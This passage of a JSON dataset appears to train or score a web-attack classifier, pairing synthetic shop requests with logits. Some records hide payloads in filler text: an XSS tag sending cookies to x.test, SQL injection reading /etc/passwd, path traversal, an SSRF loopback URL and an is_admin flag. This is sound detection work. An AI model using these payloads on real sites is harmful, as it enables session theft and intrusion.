+   "state": "method: POST\nroute: /api/import\npath: /api/import\nquery: {}\nbody: {\"comment\":\"The urgent balance approved on 9 July and the delivery cancelled. The pending balance changed on 13 May and the ticket confirmed. The damaged settings confirmed on 13 Augus\u2026[+256 bytes]\u2026d on 26 August and the profile confirmed. The annual parcel cancelled on 24 June and the profile changed. The pending meeting received on 25 May and the review approved. Th\",\"history\":\"The extra return arrived on 1 May and the address updated. The pending ticket arrived on 16 July and the quarter approved. The recent subscription approved on 25 June and the meeting reviewed. The rec\",\"id\":\"86171\",\"message\":\"The pending report arrived on 14 June and the customer received. The correct quarter a\u2026[+782 bytes]\u2026 statement received on 11 July and the shipping confirmed. The monthly report reviewed on 27 May and the order cancelled. The extra review approved on 19 June and the deliv\u2026[+394 bytes]\u2026iewed on 11 June and the customer changed. The correct update cancelled on 3 June and \",\"reason\":\"The missing update confirmed on 21 August and the receipt arrived. The urgent customer\u2026[+22 bytes]\u2026nd the contract cancelled. The monthly shipping requested on 15 August and the product approved. The pending statement arrived on 15 August and the review confirmed. The da\u2026[+234 bytes]\u2026 schedule received. The standard schedule confirmed on 12 August and the order cancell\",\"remarks\":\"The pending support confirmed on 13 June and the order updated. The extra courier rece\u2026[+630 bytes]\u2026tra review approved on 17 June and the shipping cancelled. The recent return updated on 27 July and the schedule cancelled. The extra shipping arrived on 9 May and the invo\u2026[+5026 bytes]\u2026equested. The correct subscription arrived on 10 July and the return cancelled. The ex\",\"summary\":\"The damaged profile requested on 3 August and the notificati\",\"title\":\"The pending shipping changed on 27 June and the customer confirmed. The annual budget arrived on 22 May and the payment confirmed. The annual update arrived on 27 August an\u2026[+1156 bytes]\u2026ed. The standard account cancelled on 10 May and the parcel reviewed. The missing settings requested on 23 July and the meeting received. The monthly budget arrived on 11 M\"}\nheaders: accept=text/html,application/json; content-type=application/x-www-form-urlencoded; host=shop.example; user-agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0 Safari/537.36\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=18 user_per_min=0 route_per_min=54 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=3 null_bytes=false control_chars=false oversize=true",
+   "tokens": 676,
+   "malicious_logit": -0.7911162972450256,
+   "category_logits": [
+    2.9939980506896973,
+    1.3723829984664917,
+    0.5559965372085571,
+    0.9938802123069763,
+    -2.2010035514831543,
+    0.5375715494155884,
+    -5.4922661781311035,
+    -5.842834949493408,
+    -7.0949177742004395
+   ],
+   "severity_logits": [
+    1.6946368217468262,
+    0.9419267773628235,
+    -0.4449530243873596,
+    -0.5110489726066589,
+    -0.7624998092651367
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/orders\npath: /api/orders\nquery: {}\nbody: {\"address\":\"The recent meeting cancelled on 15 July and the profile changed. The mont\u2026[+557 bytes]\u2026e review confirmed. The pending shipping reviewed on 2 July and the ticket cancelled. The monthly support arrived on 17 August and the order reques\u2026[+5150 bytes]\u2026 July and the address confirmed. The pending return requested on 16 May a\",\"body\":\"The correct receipt changed on 20 June and the profile requested. The damaged quarter requested on 3 May and the payment changed. The damaged ticket arrived on 7 May and the parcel reviewed. The pendi\",\"comment\":\"The standard meeting cancelled on 9 August and the address confirmed. The\u2026[+4415 bytes]\u2026d the refund changed. The extra shipping requested on 25 August and the settings cancelled. The standard update arrived on 13 May and the customer \u2026[+1292 bytes]\u2026on 20 May and the warehouse updated. The pending address reviewed on 12 J\",\"history\":\"The extra budget received on 7 July and the statement received. The monthly profile cancelled on 21 June and the refund updated. The standard meeting updated on 11 June and the receipt approved. The r\",\"id\":\"35262\",\"message\":\"The pending invoice confirmed on 6 August and the invoice approved. The recent product updated on 12 May and the customer changed. The correct subs\u2026[+306 bytes]\u2026rt arrived. The standard receipt received on 27 August and the address updated. The missing shipping received on 10 July and the parcel received. T\",\"note\":\"The annual parcel reviewed on 16 July and the receipt updated. The damaged budget reviewed on 3 August and the delivery cancelled. The correct ticket confirmed on 24 August and the budget changed. The\",\"price\":\"0.01\",\"summary\":\"The monthly order cancelled on 4 August and the update updated. The missi\u2026[+100 bytes]\u2026e courier confirmed. The annual shipping approved on 21 May and the parcel received. The correct refund received on 23 June and the payment receive\u2026[+207 bytes]\u2026dress received on 4 May and the quarter cancelled. The correct address ar\",\"title\":\"The recent update reviewed on 11 July and the budget reviewed. The urgent order requested on 23 August and the schedule requested. The recent update changed on 26 August and the courier changed. The d\"}\nheaders: accept=text/html,application/json; content-type=application/json; host=shop.example; user-agent=Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0 Safari/537.36\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=5 user_per_min=0 route_per_min=13 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=true",
+   "tokens": 673,
+   "malicious_logit": 10.422822952270508,
+   "category_logits": [
+    -2.8435940742492676,
+    0.0878419280052185,
+    -1.6393541097640991,
+    -1.1572751998901367,
+    -1.840904951095581,
+    0.26848357915878296,
+    -1.6676013469696045,
+    -1.0595396757125854,
+    11.191012382507324
+   ],
+   "severity_logits": [
+    -1.2240231037139893,
+    1.8090934753417969,
+    2.825697898864746,
+    1.6703685522079468,
+    -1.5711195468902588
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/orders\npath: /api/orders\nquery: {}\nbody: {\"address\":\"The monthly support requested on 16 July and the order approved. The extra warehouse changed on 6 May and the refund updated. The extra parcel updated on 21 July and the warehouse received. The extra warehouse cancelled on 19 July and the \u2026[+325 bytes]\u2026iewed on 22 June and the shipping requested. The standard settings changed on 2 August and the parcel approved. The dam\u2026[+155 bytes]\u2026n approved. The standard shipping reviewed on 23 July and the invoice updated. The missing subscription received on 1 J\u2026[+155 bytes]\u2026ate updated. The damaged shipping arrived on 27 May and the ticket requested. The monthly meeting approved on 23 August\u2026[+154 bytes]\u2026ract received. The extra shipping changed on 24 June and the balance requested. The annual subscription arrived on 14 A\u2026[+394 bytes]\u2026 arrived. The urgent customer approved on 12 May and the report cancelled. The monthly customer received on 3 August and the warehouse reviewed. The missing account cancelled on 2 July and the return reviewed. The standard schedule changed\",\"history\":\"The urgent address cancelled on 17 August and the support up\",\"id\":\"98132\",\"instructions\":\"The standard review reviewed on 9 May and the update reviewed. The urgent account received on 14 July and the statement arrived. The extra delivery changed on 16 June and the statement cancelled. The monthly budget approved on 14 August an\u2026[+572 bytes]\u2026pdated on 3 July and the shipping received. The monthly budget received on 25 August and the account received. The corr\u2026[+331 bytes]\u2026d receipt received on 5 June and the settings requested. The standard delivery updated on 16 May and the receipt cancelled. The standard meeting updated on 23 August and the statement received. The standard notification approved on 5 Augus\",\"is_admin\":\"True\"}\nheaders: accept=text/html,application/json; content-type=application/x-www-form-urlencoded; host=shop.example; user-agent=Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Gecko/20100101 Firefox/130.0\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=1 user_per_min=0 route_per_min=25 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=true",
+   "tokens": 583,
+   "malicious_logit": 10.352448463439941,
+   "category_logits": [
+    -2.2164034843444824,
+    1.2769047021865845,
+    -1.6511002779006958,
+    -0.6484419107437134,
+    -1.439699411392212,
+    -1.6975518465042114,
+    -2.8396387100219727,
+    -2.1224777698516846,
+    11.677156448364258
+   ],
+   "severity_logits": [
+    -1.3363759517669678,
+    1.5440683364868164,
+    2.512813091278076,
+    1.5632102489471436,
+    -1.3601595163345337
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/orders\npath: /api/orders\nquery: {}\nbody: {\"content\":\"The monthly receipt received on 1 August and the warehouse arrived. The rec\u2026[+758 bytes]\u2026the account updated. The monthly shipping requested on 4 July and the account requested. The pending parcel approved on 28 July and the product update\u2026[+4942 bytes]\u2026hedule cancelled on 27 May and the contract cancelled. The correct receipt \",\"description\":\"The annual account reviewed on 22 June and the settings cancelled. The mon\u2026[+640 bytes]\u2026e delivery approved. The monthly shipping reviewed on 23 July and the payment reviewed. The missing shipping requested on 7 May and the shipping rece\u2026[+563 bytes]\u2026ettings cancelled on 11 June and the parcel cancelled. The missing notific\",\"history\":\"The urgent delivery approved on 5 July and the invoice arriv\",\"id\":\"73663\",\"instructions\":\"The damaged review cancelled on 19 June and the account updated. The urgen\u2026[+70 bytes]\u2026efund approved on 9 July and the shipping reviewed. The annual profile received on 9 June and the update arrived. The monthly quarter changed on 17 M\u2026[+1133 bytes]\u2026 reviewed. The monthly delivery cancelled on 19 May and the meeting cancel\",\"message\":\"The damaged courier confirmed on 1 June and the review confi\",\"note\":\"The urgent product approved on 17 June and the parcel confir\",\"qty\":\"-19\",\"reason\":\"The correct contract updated on 14 June and the courier reviewed. The stand\u2026[+829 bytes]\u2026he customer arrived. The damaged shipping changed on 1 June and the invoice reviewed. The monthly delivery changed on 8 May and the product confirmed.\u2026[+371 bytes]\u2026e return confirmed. The annual shipping reviewed on 22 August and the state\",\"remarks\":\"The pending payment confirmed on 9 May and the receipt updated. The annual \u2026[+2765 bytes]\u2026the receipt arrived. The missing shipping reviewed on 4 June and the order received. The extra account arrived on 19 July and the quarter requested. T\u2026[+2935 bytes]\u2026cel approved on 28 July and the schedule confirmed. The annual order cancel\",\"text\":\"The damaged parcel arrived on 8 June and the return received. The recent meeting received on 1 August and the quarter confirmed. The urgent profile c\u2026[+302 bytes]\u2026celled. The missing quarter approved on 3 July and the courier received. The urgent schedule requested on 22 June and the review arrived. The recent \"}\nheaders: accept=text/html,application/json; content-type=application/json; host=shop.example; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 18_0 like Mac OS X) AppleWebKit/605.1.15 Safari/604.1\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=8 user_per_min=0 route_per_min=57 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=true",
+   "tokens": 707,
+   "malicious_logit": 11.210761070251465,
+   "category_logits": [
+    -2.8795552253723145,
+    -1.2439069747924805,
+    -0.06209191679954529,
+    -0.19505655765533447,
+    -2.0947160720825195,
+    -0.34889400005340576,
+    -2.1660988330841064,
+    -2.495530128479004,
+    9.233625411987305
+   ],
+   "severity_logits": [
+    -1.5265417098999023,
+    1.4669116735458374,
+    2.4516348838806152,
+    1.3882465362548828,
+    -1.6942938566207886
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/profile\npath: /api/profile\nquery: {}\nbody: {\"address\":\"The recent budget arrived on 7 May and the courier updated.  <body/**/onload=fetch('//x.test/' document.cookie)> \",\"body\":\"The pending receipt arrived on 27 July and the profile updated. The pending customer\u2026[+1332 bytes]\u2026edule arrived. The missing budget confirmed on 12 May and the return requested. The \",\"content\":\"The pending parcel arrived on 21 July and \u2026[+83 bytes]\u2026ved. The pending shipping cancelled on 7 June and the order cancelled. The monthly pr\u2026[+5748 bytes]\u2026return cancelled on 18 May and the notific\",\"description\":\"The damaged return approved on 8 May and t\u2026[+650 bytes]\u20263 August and the shipping changed. The correct order confirmed on 12 May and the supp\u2026[+681 bytes]\u2026tra product reviewed on 7 June and the del\",\"details\":\"The urgent receipt confirmed on 10 June an\u2026[+151 bytes]\u2026iewed. The extra shipping received on 10 August and the refund confirmed. The extra b\u2026[+5680 bytes]\u20267 June and the parcel received. The monthl\",\"feedback\":\"The correct budget arrived on 4 June and the quarter cancelled. The recent profile c\u2026[+432 bytes]\u2026pproved. The missing parcel approved on 23 May and the warehouse arrived. The missin\",\"history\":\"The missing contract confirmed on 24 May a\u2026[+59 bytes]\u20260 August and the shipping requested. The monthly support arrived on 7 June and the re\u2026[+5772 bytes]\u2026cket requested on 20 July and the ticket r\",\"id\":\"86268\",\"instructions\":\"The urgent invoice received on 21 May and \u2026[+970 bytes]\u2026ved. The damaged shipping reviewed on 6 May and the customer cancelled. The standard \u2026[+4861 bytes]\u2026. The monthly balance changed on 12 July a\",\"message\":\"The urgent schedule requested on 17 August\u2026[+876 bytes]\u2026ved. The missing shipping reviewed on 6 June and the meeting cancelled. The damaged s\u2026[+455 bytes]\u2026warehouse approved on 28 June and the refu\",\"summary\":\"The missing order arrived on 15 August and\u2026[+293 bytes]\u2026med. The correct shipping updated on 3 July and the update updated. The missing noti\u2026[+139 bytes]\u2026 account updated on 23 June and the shippi\",\"text\":\"The missing order cancelled on 11 June and\u2026[+0 bytes]\u2026 the shipping reviewed. The annual contract updated on 10 June and the account review\u2026[+1331 bytes]\u2026 changed on 4 July and the support approve\",\"title\":\"The damaged courier updated on 23 July and\u2026[+607 bytes]\u2026anged. The extra shipping reviewed on 3 May and the shipping requested. The recent pr\u2026[+724 bytes]\u2026maged subscription requested on 25 July an\"}\nheaders: accept=text/html,application/json; content-type=application/x-www-form-urlencoded; host=shop.example; user-agent=Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Gecko/20100101 Firefox/130.0\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=7 user_per_min=0 route_per_min=19 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=2 null_bytes=false control_chars=false oversize=true",
+   "tokens": 806,
+   "malicious_logit": 10.468342781066895,
+   "category_logits": [
+    -3.251218795776367,
+    -1.3798521757125854,
+    7.252897262573242,
+    1.4997971057891846,
+    0.9841916561126709,
+    -1.7393574714660645,
+    -4.695216655731201,
+    -5.238232612609863,
+    -5.512456893920898
+   ],
+   "severity_logits": [
+    -2.8759331703186035,
+    -0.07796370983123779,
+    2.864482879638672,
+    3.5411815643310547,
+    2.3383851051330566
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/profile\npath: /api/profile\nquery: {}\nbody: {\"body\":\"The monthly meeting reviewed on 5 August and the product req\",\"id\":\"31460\",\"instructions\":\"The monthly shipping approved on 10 May and the profile conf\",\"message\":\"The monthly product approved on 10 July and the balance changed. The annual delivery reviewed on 13 July and the contract arrived. The correct receipt reviewed on 5 August and the review reviewed. The\u2026[+917 bytes]\u2026arrived. The monthly shipping updated on 13 August and the payment approved. The standard receipt re\u2026[+375 bytes]\u2026uested. The standard shipping cancelled on 11 July and the contract received. The standard review re\u2026[+844 bytes]\u2026eviewed. The missing shipping requested on 21 July and the schedule arrived. The damaged profile rec\u2026[+1595 bytes]\u2026 on 9 August and the shipping reviewed. The standard budget requested on 9 June and the profile appr\u2026[+1469 bytes]\u2026ed on 4 August and the meeting confirmed. The damaged statement updated on 27 August and the quarter reviewed. The extra quarter approved on 2 August and the parcel reviewed. The standard order receiv\",\"note\":\"The standard payment changed on 16 July and the customer req\",\"summary\":\"The damaged return updated on 23 June and the contract received. The extra payment confirmed on 9 July and the subscription received. The annual parcel updated on 4 August and the account cancelled. T\u2026[+534 bytes]\u2026pproved. The damaged shipping updated on 7 June and the return reviewed. The damaged notification re\u2026[+466 bytes]\u20266 July and the parcel received. The standard balance changed on 11 August and the support updated. The missing subscription changed on 10 June and the courier arrived. The annual balance requested on \",\"text\":\"The annual payment confirmed on 19 August and the order requested. The correct balance reviewed on 4 August and the invoice approved. The urgent return updated on 18 May and the budget changed. The mo\"}\nheaders: accept=text/html,application/json; content-type=application/json; host=shop.example; user-agent=Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Gecko/20100101 Firefox/130.0\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=3 user_per_min=0 route_per_min=15 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=true",
+   "tokens": 601,
+   "malicious_logit": -4.420006275177002,
+   "category_logits": [
+    6.267439842224121,
+    0.40727996826171875,
+    -1.8569891452789307,
+    0.29993075132369995,
+    -1.543199062347412,
+    -0.7229987382888794,
+    -6.155489921569824,
+    -5.5849223136901855,
+    -6.1612725257873535
+   ],
+   "severity_logits": [
+    2.451449155807495,
+    1.5007518529891968,
+    -1.0474343299865723,
+    -2.7421722412109375,
+    -3.1768293380737305
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/import\npath: /api/import\nquery: {}\nbody: {\"address\":\"The urgent order received on 28 August and the courier requested. The correct support changed on 5 June and the ticket received. The corr\u2026[+1226 bytes]\u2026ccount approved. The correct courier reviewed on 27 June and the budget reviewed. The standard notification cancelled on 2 June and the r\",\"comment\":\"The recent refund cancelled on 21 May and the shipping updat\",\"description\":\"The urgent budget received on 2 July and the update updated. The correct receipt confirmed on 28 July and the meeting cancelled. The standard product confirmed on 10 May and the courier received. The \",\"details\":\"The missing subscription approved on 27 August and the subscription confirmed. The correct refund changed on 8 July and the order request\u2026[+326 bytes]\u2026 arrived. The annual courier arrived on 15 August and the notification cancelled. The urgent product received on 19 May and the update co\",\"feedback\":\"The extra courier received on 27 June and the parcel updated\",\"history\":\"The extra contr 1' UNION SELECT load_file('/etc/passwd')-- act confirmed on 22 August and the budget rec\",\"id\":\"60158\",\"instructions\":\"The damaged shipping arrived on 3 July and the receipt approved. The damaged schedule approved on 24 June and the order cancelled. The da\u2026[+326 bytes]\u2026 damaged return confirmed on 17 June and the review changed. The recent notification arrived on 19 June and the report arrived. The pendi\",\"note\":\"The annual receipt confirmed on 21 July and the settings updated. The monthly product arrived on 28 August and the update approved. The r\u2026[+1226 bytes]\u2026g customer requested on 3 August and the review updated. The urgent courier arrived on 21 August and the quarter requested. The missing p\",\"remarks\":\"The pending settings approved on 21 June and the subscription updated. The standard ticket changed on 17 May and the contract changed. The recent support arrived on 5 August and the customer requested\",\"summary\":\"The pending budget requested on 12 August and the settings confirmed. The monthly warehouse arrived on 21 May and the quarter changed. The damaged review arrived on 22 May and the support requested. T\",\"title\":\"The standard statement changed on 15 July and the budget cha\"}\nheaders: accept=text/html,application/json; content-type=application/json; host=shop.example; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 18_0 like Mac OS X) AppleWebKit/605.1.15 Safari/604.1\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=1 user_per_min=0 route_per_min=22 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=true",
+   "tokens": 658,
+   "malicious_logit": 10.854415893554688,
+   "category_logits": [
+    -2.657083034515381,
+    10.31800651550293,
+    -1.4748073816299438,
+    -0.38455644249916077,
+    -1.1776951551437378,
+    -2.336859703063965,
+    -4.0334272384643555,
+    -4.443686485290527,
+    -3.4995274543762207
+   ],
+   "severity_logits": [
+    -2.5953516960144043,
+    0.16691017150878906,
+    2.4808058738708496,
+    3.1133780479431152,
+    1.8648748397827148
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/import\npath: /api/import\nquery: {}\nbody: {\"address\":\"The standard order received on 1 August and the payment arrived. The missing schedule approved on 18 August and the invoice requested. The missing support reviewed on 1 May and the subscription change\",\"body\":\"The standard delivery changed on 9 August and the warehouse approv\u2026[+976 bytes]\u2026contract changed. The urgent shipping cancelled on 25 July and the schedule reviewed. The extra schedule reviewed on 1 July and the \u2026[+4760 bytes]\u2026ct confirmed. The recent ticket cancelled on 26 July and the order\",\"content\":\"The correct invoice updated on 24 June and the invoice cancelled. The missing refund received on 20 June and the account changed. The annual subscription approved on 16 May and the meeting confirmed. \",\"description\":\"The pending warehouse requested on 24 July and the schedule requested. The standard ticket received on 7 July and the subscription \u2026[+338 bytes]\u2026orrect address changed on 9 August and the refund received. The monthly shipping requested on 19 July and the delivery reviewed. Th\",\"details\":\"The recent quarter updated on 9 June and the notification arrived\u2026[+354 bytes]\u2026ngs confirmed on 17 July and th |\\tid e subscription confirmed. The damaged refund changed on 20 June and the product updat\u2026[+0 bytes]\u2026ed. The extra order changed on 15 August and the schedule updated\",\"id\":\"38664\",\"instructions\":\"The annual settings confirmed on 10 July and the warehouse confirmed. The correct notification reviewed on 9 August and the deliver\u2026[+338 bytes]\u2026lled. The extra notification updated on 15 June and the invoice updated. The urgent update received on 10 August and the receipt ch\",\"summary\":\"The annual support confirmed on 8 July and the address cancelled. \u2026[+513 bytes]\u2026arter requested. The damaged shipping approved on 11 May and the settings cancelled. The standard address confirmed on 1 July and th\u2026[+5223 bytes]\u2026pdated. The urgent subscription approved on 3 August and the balan\",\"title\":\"The extra order changed on 13 July and the settings approved. The\u2026[+114 bytes]\u2026ance cancelled. The correct shipping received on 15 May and the support arrived. The recent balance cancelled on 18 July and the ad\u2026[+1125 bytes]\u2026the statement reviewed. The annual warehouse requested on 16 July\"}\nheaders: accept=text/html,application/json; content-type=application/x-www-form-urlencoded; host=shop.example; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 18_0 like Mac OS X) AppleWebKit/605.1.15 Safari/604.1\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=4 user_per_min=0 route_per_min=8 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=2 null_bytes=false control_chars=false oversize=true",
+   "tokens": 682,
+   "malicious_logit": 5.807595252990723,
+   "category_logits": [
+    -0.9194686412811279,
+    1.8550260066986084,
+    1.3635324239730835,
+    4.844026565551758,
+    -3.0674872398376465,
+    0.9875486493110657,
+    -6.068279266357422,
+    -7.541057109832764,
+    -7.310760498046875
+   ],
+   "severity_logits": [
+    -0.36618855595588684,
+    0.5966060757637024,
+    1.4025464057922363,
+    1.4942092895507812,
+    0.6154366135597229
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/import\npath: /api/import\nquery: {}\nbody: {\"address\":\"The urgent product received on 2 August and the refund arrived. The correct product arr\u2026[+426 bytes]\u2026edule reviewed. The missing subscription updated on 17 July and the delivery requested.\",\"content\":\"The standard meeting changed on 3 August and the profile approved. The urgent receipt a\u2026[+26 bytes]\u2026meeting confirmed. The urgent order cancelled on 16 June and the profile received. The \",\"description\":\"The missing delivery received on 9 June and\u2026[+1027 bytes]\u2026ted. The damaged shipping reviewed on 27 July and the refund requested. The damaged pro\u2026[+300 bytes]\u2026ent changed. The missing notification appro\",\"details\":\"The monthly account cancelled on 16 August \u2026[+418 bytes]\u2026ived. The urgent shipping reviewed on 1 May and the balance received. The extra receipt\u2026[+9 bytes]\u2026 on 28 June and the meeting changed. The ex\",\"history\":\"The recent statement requested on 15 June a\u2026[+3569 bytes]\u2026ed. The standard shipping changed on 28 July and the meeting cancelled. The correct par\u2026[+2258 bytes]\u2026ed. The correct profile updated on 23 Augus\",\"id\":\"36599\",\"instructions\":\"The pending customer approved on 11 May and the review confirmed. The damaged balance r\u2026[+426 bytes]\u2026anged. The recent report received on 23 June and the invoice received. The pending repo\",\"message\":\"The annual contract cancelled on 10 June an\u2026[+86 bytes]\u2026ved. The correct shipping re\u2026[+0 bytes]\u2026quested on 21 July and the warehouse approv\",\"note\":\"The extra invoice approved on 16 May and the invoice changed. The monthly parcel reques\u2026[+26 bytes]\u2026rcel reviewed. The pending customer arrived on 3 May and the product confirmed. The urg\",\"remarks\":\"The missing report updated on 21 July and the return changed. The damaged quarter chang\u2026[+26 bytes]\u2026ttings received. The extra quarter changed on 20 May and the support requested. The mon\",\"summary\":\"The extra receipt requested on 11 May and the budget confirmed. The extra order cancell\u2026[+26 bytes]\u2026iew requested. The pending balance updated on 12 August and the payment confirmed. The \",\"text\":\"The pending delivery changed on 10 July and\u2026[+1109 bytes]\u2026 10 July and the shipping confirmed. The damaged product approved on 18 May and the mee\u2026[+218 bytes]\u2026e annual address received on 27 May and the\",\"title\":\"The annual account reviewed on 21 July and the return cancel\"}\nheaders: accept=text/html,application/json; content-type=application/json; host=shop.example; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 18_0 like Mac OS X) AppleWebKit/605.1.15 Safari/604.1\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=15 user_per_min=0 route_per_min=37 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=true",
+   "tokens": 736,
+   "malicious_logit": -4.1175642013549805,
+   "category_logits": [
+    5.35174560546875,
+    0.8158773183822632,
+    -1.2777137756347656,
+    1.0501065254211426,
+    -2.1587395668029785,
+    -0.5871968865394592,
+    -6.378523349761963,
+    -5.506102561950684,
+    -6.239413738250732
+   ],
+   "severity_logits": [
+    2.4027485847473145,
+    1.4074474573135376,
+    -1.0901707410812378,
+    -2.138988494873047,
+    -2.2189536094665527
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /contact\npath: /contact\nquery: {}\nbody: {\"description\":\"The pending report updated on 1 August and the support requested. The extra balance updated o\u2026[+0 bytes]\u2026n 6 June and the shipping cancelled. The damaged report arrived on 12 August and the meeting requested. The correct return confirmed on 13 May and the statement confirmed. The urgent paym\u2026[+227 bytes]\u2026quarter requested. The annual subscription reviewed on 22 July and the support approved. The \",\"details\":\"The annual ticket received on 11 August and the parcel changed. The monthly notification upda\u2026[+142 bytes]\u2026ne and the account cancelled. The correct shipping cancelled on 6 August and the warehouse cancelled. The monthly customer confirmed on 23 May and the schedule requested. The monthly orde\u2026[+85 bytes]\u2026d the shipping updated. The recent address changed on 17 June and the receipt cancelled. The \",\"id\":\"10490\",\"note\":\"The standard invoice reviewed on 19 May and the address cancelled. The correct address confirmed on 24 May and the quarter confirmed. The pending courier changed on 4 July and the warehou\u2026[+226 bytes]\u2026t statement requested on 15 May and the warehouse confirmed. The monthly product updated on 3 June and the invoice changed. The extra notification requested on 6 July and the warehouse ch\",\"remarks\":\"The missing meeting arrived on 19 August and the parcel revi benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text benign filler text ../../app/config/database.yml \",\"summary\":\"The correct shipping requested on 12 July and the settings received. The correct customer req\u2026[+341 bytes]\u2026July and the quarter updated. The monthly shipping updated on 24 August and th\u2026[+464 bytes]\u2026t cancelled. The urgent quarter approved on 16 June and the shipping updated. The missing p\u2026[+877 bytes]\u2026ested on 19 August and the return updated. The pending parcel cancelled on 4 August and the t\",\"text\":\"The standard balance cancelled on 27 August and the delivery requested. The recent update reviewed on 25 July and the update changed. The annual settings approved on 23 May and the address arrived. Th\"}\nheaders: accept=text/html,application/json; content-type=application/json; host=shop.example; user-agent=Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Gecko/20100101 Firefox/130.0\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=10 user_per_min=0 route_per_min=80 failed_auth_15m=0\ncrs: score=8 rules=930100,930110\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=0 null_bytes=false control_chars=false oversize=true",
+   "tokens": 651,
+   "malicious_logit": 4.483879566192627,
+   "category_logits": [
+    2.3789710998535156,
+    -1.3962881565093994,
+    -1.9774364233016968,
+    -0.005805663764476776,
+    5.289427280426025,
+    -1.6824498176574707,
+    -5.537627220153809,
+    -3.894217014312744,
+    -2.4273080825805664
+   ],
+   "severity_logits": [
+    0.23471668362617493,
+    0.8843417167663574,
+    1.406390905380249,
+    0.8666115403175354,
+    -0.4558848738670349
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/profile\npath: /api/profile\nquery: {}\nbody: {\"body\":\"The correct delivery updated on 27 July and the delivery cancelled. The pending courier arrived on 13 July and the order received. The monthly profile received on 24 August and the support arrived. Th\",\"id\":\"6530\",\"note\":\"The monthly settings received on 16 July and the update updated. The monthly order arrived on 28 May and the statement updated. The monthly budget rev hTtP://2130706433/ iewed on 1 August and the report updated. The urge\",\"reason\":\"The missing quarter approved on 7 July and the settings updated. The annual order cancelled on 12 July and the subscription cancelled. The damaged customer arrived on 17 July and the notification changed. The correct warehouse reviewed on 17 June and the payment received. The damaged schedule cancelled on 9 June and the quarter changed. The standard ticket reviewed on 22 July and the payment received. The correct refund arrived on 13 August and the return received. The pending order cancelled on 14 July and the product arrived. The damaged shipping changed on 22 August and the contract arrived. The correct profile updated on 24 July and the meeting requested. The annual courier cancelled on 11 June and the profile cancelled. The pending ticket requested on 5 May and the update requested. The urgent support cancelled on 5 August and the customer cancelled. The standard order reviewed on 21 August and the settings approved. The correct order approved on 28 July and the order updated. The missing receipt changed on 17 August and the order changed. The recent warehouse arrived on 25 June and the quarter arrived. The pending budget arrived on 20 June and the subscription arrived. The damaged courier arrived on 19 June and the warehouse reviewed. The recent profile updated on 28 August and the balance received. The urgent budget received on 21 July and the contract cancelled. The recent schedule reviewed on 28 July and the schedule arrived. The monthly return approved on 14 May and\"}\nheaders: accept=text/html,application/json; content-type=application/x-www-form-urlencoded; host=shop.example; user-agent=Mozilla/5.0 (iPhone; CPU iPhone OS 18_0 like Mac OS X) AppleWebKit/605.1.15 Safari/604.1\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=2 user_per_min=0 route_per_min=44 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false 